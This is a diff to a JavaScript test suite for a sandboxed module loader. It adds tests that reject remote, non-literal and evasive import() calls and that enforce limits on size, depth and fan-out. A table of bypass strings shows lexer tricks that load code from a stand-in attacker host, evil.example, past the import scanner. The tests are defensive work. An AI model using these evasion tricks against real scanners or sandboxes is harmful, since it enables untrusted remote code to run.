@@ -42,8 +42,43 @@ test('an https: specifier is GT_BAD_PROGRAM, and so are //host and same-origin f
 test('a non-literal import() is GT_BAD_PROGRAM naming its line', async () => {
   const src = 'const name = "x";\nexport default async () => import("./" + name + ".mjs");';
   await badProgram(load('main.mjs', { '/play/main.mjs': src }), /main\.mjs line 2 has an import\(\)/);
-  await badProgram(load('main.mjs', { '/play/main.mjs': 'import(name)' }), /worked out at run time/);
-  await badProgram(load('main.mjs', { '/play/main.mjs': 'import(`./${n}.mjs`)' }), /worked out at run time/);
+  await badProgram(load('main.mjs', { '/play/main.mjs': 'import(name)' }), /can't follow/);
+  await badProgram(load('main.mjs', { '/play/main.mjs': 'import(`./${n}.mjs`)' }), /can't follow/);
+});
+
+// Each of these once loaded https://evil.example/x.mjs (farrier and dynamite, PR 4).
+const BYPASSES = {
+  'spread before import()': 'const a = [...import("https://evil.example/x.mjs")];',
+  'import() then a block on the next line': 'import("https://evil.example/x.mjs")\n{}',
+  'regex after an if (…) holding a quote': "if (1) /'/.test(x); import(\"https://evil.example/x.mjs\"); // '",
+  'CRLF line continuation in a string': '"a\\\r\nb"; import("https://evil.example/x.mjs"); // "',
+  'hashbang ending at CR': '#!/x\rimport("https://evil.example/x.mjs")',
+  'hashbang ending at U+2028': '#!/x import("https://evil.example/x.mjs")',
+  'object literal } then division': 'var o = {} / 2; import("https://evil.example/x.mjs"); // /',
+  'import.source()': 'import.source("https://evil.example/x.mjs");',
+  'import.defer()': 'import.defer("https://evil.example/x.mjs");',
+  'a template argument': 'import(`https://evil.example/x.mjs`);',
+  'a second argument': 'import("./ok.mjs", { with: { type: "json" } });',
+  'a method named import': 'class K { import(x) { return x; } }',
+  'a property call named import': 'obj.import("./x.mjs");',
+};
+for (const [name, src] of Object.entries(BYPASSES)) {
+  test(`fail closed: ${name} is refused`, async () => {
+    // Seen either as an import (then refused as a full URL) or as one the scanner refuses; never missed.
+    const { imports, nonLiteral } = scanImports(src);
+    assert.ok(nonLiteral.length > 0 || imports.length > 0, 'the import( was missed');
+    await badProgram(load('main.mjs', { '/play/main.mjs': src }), /can't follow|full URL/);
+  });
+}
+
+test('the lexer stays linear on 20k unclosed import( and export{', () => {
+  for (const unit of ['import(', 'export{', 'import{', 'export*']) {
+    const src = unit.repeat(20000);
+    const t0 = performance.now();
+    scanImports(src);
+    const ms = performance.now() - t0;
+    assert.ok(ms < 1000, `${unit} x20k took ${ms.toFixed(0)} ms`);
+  }
 });
 
 test('a two-file cycle is GT_BAD_PROGRAM naming the loop', async () => {
@@ -77,19 +112,17 @@ test('real imports are found with their exact literal span', () => {
     'export { h, i as j } from "./reexp.mjs";',
     'export { local };',
     'const lazy = () => import("./lazy.mjs");',
-    'const lazy2 = () => import(`./lazy2.mjs`, { with: {} });',
     'const tpl = `${await import("./in-template.mjs")}`;',
-    'obj.import("./not-an-import"); import.meta.url;',
-    'class K { import(x) { return x; } }',
+    'obj.import; import.meta.url; const o = { import: 1 };',
   ].join('\n');
   const { imports, nonLiteral } = scanImports(src);
   assert.deepEqual(nonLiteral, []);
   assert.deepEqual(imports.map((i) => i.specifier), [
     './a.mjs', './b.mjs', './e.mjs', './side.mjs', './f.mjs', './star.mjs', './ns.mjs', './reexp.mjs',
-    './lazy.mjs', './lazy2.mjs', './in-template.mjs',
+    './lazy.mjs', './in-template.mjs',
   ]);
   for (const imp of imports) assert.equal(src.slice(imp.start + 1, imp.end - 1), imp.specifier);
-  assert.deepEqual(imports.map((i) => i.dynamic).filter(Boolean).length, 3);
+  assert.deepEqual(imports.map((i) => i.dynamic).filter(Boolean).length, 2);
 });
 
 test('a regex after return or ( is skipped; a division after ) is not a regex', () => {
@@ -175,9 +208,84 @@ test("the runner's own graph loads with allowNonLiteral, and only with it", asyn
   const read = (p) => readFileSync(new URL(`../${p}`, import.meta.url), 'utf8');
   const files = { '/src/runner/wasi.mjs': read('runner/wasi.mjs'), '/src/runner/js.mjs': read('runner/js.mjs'), '/src/knobs.mjs': read('knobs.mjs') };
   const url = 'https://games.example/src/runner/wasi.mjs';
-  await badProgram(loadProgram(url, { fetch: site(files) }), /worked out at run time/);
+  await badProgram(loadProgram(url, { fetch: site(files) }), /can't follow/);
   const p = await loadProgram(url, { fetch: site(files), allowNonLiteral: true });
   assert.deepEqual(p.modules.map((m) => new URL(m.url).pathname), ['/src/knobs.mjs', '/src/runner/js.mjs', '/src/runner/wasi.mjs']);
+});
+
+test('fetches send no credentials; a redirect to another origin is GT_BLOCKED_SRC', async () => {
+  const seen = [];
+  const fetch = async (url, init) => {
+    seen.push(init.credentials);
+    const res = new Response('export default () => 0;');
+    Object.defineProperty(res, 'url', { value: url.includes('hop') ? 'https://evil.example/x.mjs' : url });
+    return res;
+  };
+  await loadProgram(`${BASE}main.mjs`, { fetch });
+  assert.deepEqual(seen, ['omit']);
+  await assert.rejects(loadProgram(`${BASE}hop.mjs`, { fetch }), (e) => e.code === 'GT_BLOCKED_SRC' && /https:\/\/evil\.example/.test(e.why));
+});
+
+// A body of `total` bytes served in 1 MiB chunks, counting what was actually pulled.
+function bigBody(total, counter, withLength) {
+  const chunk = new Uint8Array(1 << 20).fill(32);
+  const body = new ReadableStream({
+    pull(c) {
+      if (counter.pulled >= total) return c.close();
+      counter.pulled += chunk.length;
+      c.enqueue(chunk);
+    },
+  });
+  return new Response(body, { headers: withLength ? { 'content-length': String(total) } : {} });
+}
+
+test('a 300 MB entry is refused early, by its length or while streaming', async () => {
+  for (const withLength of [true, false]) {
+    const counter = { pulled: 0 };
+    const fetch = async () => bigBody(300 * 1048576, counter, withLength);
+    await assert.rejects(loadProgram(`${BASE}big.mjs`, { fetch }), (e) => e.code === 'GT_BAD_PROGRAM' && /over 16 MB/.test(e.why));
+    assert.ok(counter.pulled <= 18 * 1048576, `pulled ${counter.pulled} bytes`);
+  }
+});
+
+test('a 5000-deep chain is refused at LOAD_MAX_DEPTH without fetching it all', async () => {
+  const calls = [];
+  const fetch = async (url) => {
+    calls.push(url);
+    const n = Number(new URL(url).searchParams.get('n') ?? 0);
+    return new Response(n < 5000 ? `import "./m.mjs?n=${n + 1}";` : '');
+  };
+  await badProgram(loadProgram(`${BASE}m.mjs`, { fetch }), /nest more than 64 deep/);
+  assert.ok(calls.length <= 66, `${calls.length} requests`);
+});
+
+test('a fan-out of 3000, or a module with 100k imports, is refused before any import is requested', async () => {
+  for (const n of [3000, 100000]) {
+    const calls = [];
+    const body = Array.from({ length: n }, (_, i) => `import "./m.mjs?${i}";`).join('\n');
+    const fetch = async (url) => {
+      calls.push(url);
+      return new Response(url.endsWith('main.mjs') ? body : '');
+    };
+    await badProgram(loadProgram(`${BASE}main.mjs`, { fetch }), /more than 256 files/);
+    assert.equal(calls.length, 1);
+  }
+});
+
+test('requests run at most LOAD_MAX_PARALLEL at a time', async () => {
+  let now = 0;
+  let peak = 0;
+  const fetch = async (url) => {
+    now++;
+    peak = Math.max(peak, now);
+    await new Promise((r) => setTimeout(r, 2));
+    now--;
+    const body = url.endsWith('main.mjs') ? Array.from({ length: 40 }, (_, i) => `import "./m${i}.mjs";`).join('\n') : '';
+    return new Response(body);
+  };
+  const p = await loadProgram(`${BASE}main.mjs`, { fetch });
+  assert.equal(p.modules.length, 41);
+  assert.equal(peak, 8);
 });
 
 test('programType reads the type attribute first, then the extension', () => {
